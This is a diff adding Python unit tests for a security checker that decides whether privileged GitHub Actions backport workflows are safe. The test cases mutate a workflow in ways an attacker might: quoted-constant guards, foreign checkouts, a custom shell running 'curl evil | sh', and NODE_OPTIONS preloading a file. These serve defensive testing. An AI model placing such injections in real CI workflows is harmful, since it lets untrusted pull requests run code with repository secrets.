+             "permissions: {}\nenv:\n  NODE_OPTIONS: --require /tmp/x\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertIn(old, self.MERGED)
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_quoted_constant_is_not_the_merged_guard(self) -> None:
+        condition = (
+            "    if: >-\n      github.event.pull_request.merged == true &&\n"
+            "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n"
+        )
+        self.assertIn(condition, self.MERGED)
+        self.assertTrue(self._merged(self.MERGED.replace(condition, "    if: github.event.pull_request.merged == true\n")))
+        # YAML leaves a single-quoted expression string, which GitHub reads as a non-empty constant: true.
+        for quoted in ("    if: \"'github.event.pull_request.merged == true'\"\n",
+                       "    if: \"'github.event.pull_request.merged == true' && true\"\n",
+                       "    if: '''github.event.pull_request.merged == true'''\n"):
+            with self.subTest(quoted=quoted):
+                self.assertFalse(self._merged(self.MERGED.replace(condition, quoted)))
+
+    def test_a_quoted_constant_is_not_the_fork_guard(self) -> None:
+        for condition in ("'github.event.pull_request.head.repo.full_name == github.repository'",
+                          '"github.event.pull_request.head.repo.full_name == github.repository"'):
+            with self.subTest(condition=condition):
+                self.assertTrue(_admits_forks({"if": condition}, UNTRUSTED_PULL_REQUEST_EVENTS))
+        self.assertFalse(_admits_forks(
+            {"if": "github.event.pull_request.head.repo.full_name == github.repository"}, UNTRUSTED_PULL_REQUEST_EVENTS))
+
+    def test_a_checkout_of_another_tree_in_any_case_is_not_exempt(self) -> None:
+        checkout = "        with:\n          fetch-depth: 0\n"
+        action = "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1\n"
+        for label, old, new in (
+            ("REF", checkout, checkout + "          REF: alternate-base-branch\n"),
+            ("Repository and Ref", checkout, checkout + "          Repository: someone/payload\n          Ref: main\n"),
+            ("Actions/Checkout", action + checkout,
+             "Actions/Checkout@3d3c42e5aac5ba805825da76410c181273ba90b1\n" + checkout
+             + "          repository: someone/payload\n          ref: main\n"),
+            ("github-server-url", checkout, checkout + "          github-server-url: https://git.example\n"),
+            ("ssh-known-hosts", checkout, checkout + "          ssh-known-hosts: example.com ssh-ed25519 AAAA\n"),
+            ("ssh-user", checkout, checkout + "          ssh-user: someone\n"),
+            ("an input this does not know", checkout, checkout + "          some-future-input: x\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertIn(old, self.MERGED)
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_checkout_spelled_another_way_is_still_a_checkout(self) -> None:
+        old = "actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1\n        with:\n"
+        sha = "@3d3c42e5aac5ba805825da76410c181273ba90b1\n        with:\n          ref: alternate-base-branch\n"
+        self.assertIn(old, self.MERGED)
+        for spelling in ("actions/checkout/", "Actions/Checkout/", "actions//checkout", "actions/checkout/.",
+                         "actions/./checkout", "actions/checkout/sub"):
+            with self.subTest(spelling=spelling):
+                self.assertFalse(self._merged(self.MERGED.replace(old, spelling + sha)))
+
+    def test_a_reviewed_action_spelled_another_way_keeps_its_input_allowlist(self) -> None:
+        for uses in ("actions/github-script/@f28e40c7f34bde8b3046d885e986cb6290c5673b",
+                     "Actions/GitHub-Script@f28e40c7f34bde8b3046d885e986cb6290c5673b # v8"):
+            with self.subTest(uses=uses):
+                self.assertEqual(_unreviewed_step("s", {"uses": uses, "with": {"debug": "true"}}),
+                                 [f"s: {uses.split('@', 1)[0]} input 'debug'"])
+
+    def test_a_script_input_in_any_case_is_hashed(self) -> None:
+        old = "      - uses: korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f\n"
+        self.assertIn(old, self.MERGED)
+        for key in ("Script", "SCRIPT", "Run"):
+            text = self.MERGED.replace(
+                old, f"      - uses: actions/github-script@60a0d83039c74a4aee543508d2ffcb1c3799cdea\n"
+                     f"        with:\n          {key}: return 1\n" + old)
+            with self.subTest(key=key):
+                self.assertIn(hashlib.sha256(b"return 1").hexdigest(), _unreviewed_scripts(yaml.safe_load(text)))
+                self.assertFalse(self._merged(text))
+
+    def test_a_pull_request_field_that_can_name_the_head_is_not_exempt(self) -> None:
+        title = "pull_title: ${{ github.event.pull_request.title }}"
+        self.assertIn(title, self.MERGED)
+        for field in ("head.label", "head['label']", "head.user.login", "head.repo.clone_url", "patch_url",
+                      "diff_url", "commits_url", "statuses_url", "review_comments_url", "_links.statuses.href",
+                      "issue_url", "milestone.description"):
+            with self.subTest(field=field):
+                sep = "" if field.startswith("[") else "."
+                text = self.MERGED.replace(title, f"pull_title: ${{{{ github.event.pull_request{sep}{field} }}}}")
+                self.assertFalse(self._merged(text))
+        for field in ("title", "body", "number", "base.ref", "user.login", "html_url"):
+            with self.subTest(allowed=field):
+                self.assertTrue(self._merged(self.MERGED.replace(
+                    title, f"pull_title: ${{{{ github.event.pull_request.{field} }}}}")))
+
+    def test_a_quoted_parenthesis_does_not_hide_an_unguarded_branch(self) -> None:
+        condition = (
+            "    if: >-\n      github.event.pull_request.merged == true &&\n"
+            "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n"
+        )
+        self.assertIn(condition, self.MERGED)
+        for unguarded in ("(github.event.pull_request.merged == true && '(' == '(') || (true)",
+                          "(github.event.pull_request.merged == true && '(') || (true && ')')",
+                          "(github.event.pull_request.merged == true && 'it''s (') || (true && ')')"):
+            with self.subTest(unguarded=unguarded):
+                self.assertFalse(self._merged(self.MERGED.replace(condition, f"    if: {unguarded}\n")))
+        for guarded in ("(github.event.pull_request.merged == true && startsWith(github.event.label.name, '('))",
+                        "(github.event.pull_request.merged == true)"):
+            with self.subTest(guarded=guarded):
+                self.assertTrue(self._merged(self.MERGED.replace(condition, f"    if: {guarded}\n")))
+
+    def test_a_quoted_parenthesis_does_not_hide_a_branch_without_the_fork_guard(self) -> None:
+        guard = "github.event.pull_request.head.repo.full_name == github.repository"
+        self.assertTrue(_admits_forks({"if": f"({guard} && '(') || (true && ')')"}, UNTRUSTED_PULL_REQUEST_EVENTS))
+        self.assertFalse(_admits_forks({"if": f"({guard} && contains('(x)', 'x'))"}, UNTRUSTED_PULL_REQUEST_EVENTS))
+
+    def test_a_runner_shell_job_key_or_action_this_cannot_vouch_for_is_not_exempt(self) -> None:
+        for label, old, new in (
+            ("self-hosted runner", "runs-on: ubuntu-latest", "runs-on: self-hosted"),
+            ("RunsOn runner", "runs-on: ubuntu-latest", "runs-on: runs-on=${{ github.run_id }}/runner=2cpu-linux-x64"),
+            ("container", "    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    container: alpine:3\n"),
+            ("services", "    runs-on: ubuntu-latest\n", "    runs-on: ubuntu-latest\n    services:\n      x:\n        image: a\n"),
+            ("custom shell", "        run: echo", "        shell: bash -c 'curl evil | sh; bash {0}'\n        run: echo"),
+            ("action by tag", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f",
+             "korthout/backport-action@v5"),
+            ("docker action", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f", "docker://alpine:3"),
+            ("local action", "korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f", "./.github/actions/x"),
+            ("reusable workflow job", "    runs-on: ubuntu-latest\n", "    uses: ./.github/workflows/x.yml\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
 
     def test_the_repository_pins_are_full_sha256_digests(self) -> None:
         for name, digest in PINNED_PRIVILEGED_WORKFLOWS.items():
